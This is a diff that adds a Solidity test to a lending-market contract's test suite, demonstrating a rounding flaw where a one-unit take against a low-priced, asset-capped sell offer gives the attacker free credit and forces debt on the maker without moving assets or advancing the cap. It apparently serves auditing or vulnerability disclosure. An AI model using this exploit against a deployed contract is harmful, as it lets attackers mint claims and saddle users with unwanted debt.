@@ -888,6 +888,54 @@ contract TakeTest is BaseTest {
         assertGt(midnight.totalUnits(id), totalUnitsBefore);
     }
 
+    // Critical: symmetric bypass on sell offers (buy=false) with low price + maxAssets.
+    // Attacker (taker) gets free credit (claim), victim maker gets forced debt, 0 assets move,
+    // consumed cap not advanced. This allows minting claims against the market's withdrawable
+    // or forcing unwanted positions on makers.
+    function testCriticalMaxAssetsBypassSellOfferProfitable() public {
+        // Low price sell offer (deep discount for the "borrower" maker).
+        // At low enough price, units=1 produces 0 sellerAssets (the capped side for sell offers).
+        borrowerOffer.maxUnits = 0;
+        borrowerOffer.maxAssets = 10; // small cap
+        borrowerOffer.tick = MAX_TICK - 20; // sufficiently low price for 0-asset on small units
+
+        // No need to pre-fund much; the bypass doesn't require the maker to receive assets.
+        address attacker = makeAddr("attacker");
+        // Give attacker some dust for gas/fees if needed, but not for the take itself.
+        deal(address(loanToken), attacker, 1e18);
+
+        uint256 victimCreditBefore = midnight.creditOf(id, borrower);
+        uint256 victimDebtBefore = midnight.debtOf(id, borrower);
+        uint256 attackerCreditBefore = midnight.creditOf(id, attacker);
+        uint256 totalUnitsBefore = midnight.totalUnits(id);
+        uint256 consumedBefore = midnight.consumed(borrower, borrowerOffer.group);
+
+        // Attacker takes tiny units against the capped sell offer.
+        // Because sellerAssets rounds to 0, consumed does not advance, but units are applied.
+        vm.prank(attacker);
+        (uint256 buyerAssets, uint256 sellerAssets) = midnight.take(
+            borrowerOffer, hex"", 1, attacker, attacker, address(0), hex""
+        );
+
+        assertEq(buyerAssets, 0, "buyer assets should round to 0 at this price/units");
+        assertEq(sellerAssets, 0, "seller assets (capped side) should round to 0");
+
+        // Cap NOT consumed (the bypass):
+        assertEq(midnight.consumed(borrower, borrowerOffer.group), consumedBefore, "consumed must not advance on 0-assets take");
+
+        // But positions changed: attacker (buyer in this take) got free credit.
+        assertGt(midnight.creditOf(id, attacker), attackerCreditBefore, "attacker minted free credit");
+        // Victim maker forced more debt without receiving proceeds.
+        assertGt(midnight.debtOf(id, borrower), victimDebtBefore, "victim forced extra debt");
+
+        // Market totalUnits inflated without corresponding asset inflow.
+        assertGt(midnight.totalUnits(id), totalUnitsBefore, "totalUnits inflated for free");
+
+        // The free credit is a real claim. If the market ever has withdrawable (from other repays etc.),
+        // the attacker can withdraw it. Even without, the victim now has extra obligation.
+        // This is the core unit accounting violation for maxAssets offers.
+    }
+
     // test ratifier dispatch.
 
     function testTakeByRatificationSameAsMaker(uint256 otherPrivateKey, address sender) public {
